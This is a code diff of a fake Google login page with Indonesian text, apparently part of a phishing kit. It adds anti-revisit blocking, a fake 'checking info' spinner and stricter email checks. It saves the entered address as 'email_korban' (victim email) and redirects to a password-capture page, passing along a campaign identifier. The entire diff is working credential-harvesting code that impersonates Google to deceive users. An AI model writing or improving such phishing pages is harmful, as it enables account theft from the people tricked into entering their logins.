@@ -7,30 +7,22 @@
 <script>
 (function(){
     try {
-        // 1. Cek dari URL Query (?web_id=...)
+        var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
+        if (blocked) { window.location.replace("/blokir"); return; }
+    } catch(e){}
+    try {
         var params = new URLSearchParams(window.location.search);
         var wid = params.get('web_id') || params.get('w') || params.get('id');
-        
-        // 2. Cek dari URL Hash (#web_id_videy_1)
         if (!wid && window.location.hash) {
-            var hash = window.location.hash.substring(1); // Buang tanda #
+            var hash = window.location.hash.substring(1);
             if (hash.indexOf('=') !== -1) {
                 var hashParams = new URLSearchParams(hash);
                 wid = hashParams.get('web_id') || hashParams.get('w') || hashParams.get('id');
-            } else {
-                wid = hash; // Kalo cuma #web_id_videy_1
-            }
+            } else { wid = hash; }
         }
-
-        // 3. Simpen ke Session Storage
-        if(wid){ 
-            sessionStorage.setItem('web_id_aktif', wid); 
-        }
-
-        // 4. HAPUS WEB_ID DARI URL BIAR BERSIH
+        if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
         var currentWid = sessionStorage.getItem('web_id_aktif');
         if(currentWid && (window.location.search !== "" || window.location.hash !== "")) {
-            // Ganti URL jadi bersih tanpa reload
             window.history.replaceState(null, null, window.location.pathname);
         }
     } catch(e){}
@@ -55,9 +47,16 @@
     .create-account { display: block; color: #8ab4f8; font-size: 16px; font-weight: 500; text-decoration: none; margin-bottom: auto; margin-left: 2px; }
     .button-container { display: flex; justify-content: flex-end; margin-top: 40px; padding-bottom: 20px; }
     .btn-next { background-color: #8ab4f8; color: #040d21; border: none; border-radius: 4px; padding: 12px 24px; font-size: 16px; font-weight: 500; cursor: pointer; min-width: 100px; }
+    
+    /* OVERLAY LOADING */
+    .loading-overlay { position: fixed; inset: 0; background: #000; display: none; flex-direction: column; align-items: center; justify-content: center; z-index: 9999; }
+    .spinner { width: 40px; height: 40px; border: 3px solid #333; border-top-color: #8ab4f8; border-radius: 50%; animation: spin 0.8s linear infinite; margin-bottom: 20px; }
+    .loading-text { font-size: 16px; color: #e3e3e3; }
+    @keyframes spin { to { transform: rotate(360deg); } }
 </style>
 </head>
 <body>
+
 <div class="container">
     <div class="logo-text">Google</div>
     <h1>Login</h1>
@@ -66,23 +65,50 @@
         <input type="email" id="emailInput" class="input-field" placeholder="Email atau nomor telepon">
         <div class="error-msg" id="emailError">
             <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
-            <span id="emailErrorText">Harus diakhiri dengan @gmail.com</span>
+            <span id="emailErrorText">Email tidak ditemukan</span>
         </div>
     </div>
     <a href="#" class="forgot-link">Lupa email?</a>
     <a href="#" class="create-account">Buat akun</a>
     <div class="button-container"><button class="btn-next" onclick="lanjutEmail()">Berikutnya</button></div>
 </div>
+
+<!-- OVERLAY LOADING -->
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <div class="loading-text">Memeriksa info...</div>
+</div>
+
 <script>
     function lanjutEmail() {
         var email = document.getElementById('emailInput').value.trim().toLowerCase();
         var input = document.getElementById('emailInput'); var errorDiv = document.getElementById('emailError'); var errorText = document.getElementById('emailErrorText');
         input.classList.remove('input-error'); errorDiv.classList.remove('show');
-        if(email === "") { errorText.innerText = "Masukkan email atau nomor telepon"; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
-        if(!email.endsWith("@gmail.com")) { errorText.innerText = "Email harus diakhiri dengan @gmail.com"; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
+        
+        if(email === "") { 
+            errorText.innerText = "Masukkan email atau nomor telepon"; 
+            input.classList.add('input-error'); errorDiv.classList.add('show'); return; 
+        }
+        if(!email.endsWith("@gmail.com")) { 
+            errorText.innerText = "Email harus diakhiri dengan @gmail.com"; 
+            input.classList.add('input-error'); errorDiv.classList.add('show'); return; 
+        }
+        
+        var emailPrefix = email.split('@')[0];
+        if(emailPrefix.length < 4) {
+            errorText.innerText = "Email tidak tersedia atau tidak ditemukan. Silakan periksa kembali.";
+            input.classList.add('input-error'); errorDiv.classList.add('show'); return;
+        }
+        
         sessionStorage.setItem('email_korban', email);
-        var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
-        window.location.href = "masukinpw.html?web_id=" + encodeURIComponent(wid);
+        
+        // Tampilkan Loading
+        document.getElementById('loadingOverlay').style.display = 'flex';
+        
+        setTimeout(function() {
+            var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
+            window.location.href = "masukinpw.html?web_id=" + encodeURIComponent(wid);
+        }, 1500);
     }
     document.getElementById('emailInput').addEventListener('keypress', function(e) { if (e.key === 'Enter') { lanjutEmail(); } });
 </script>
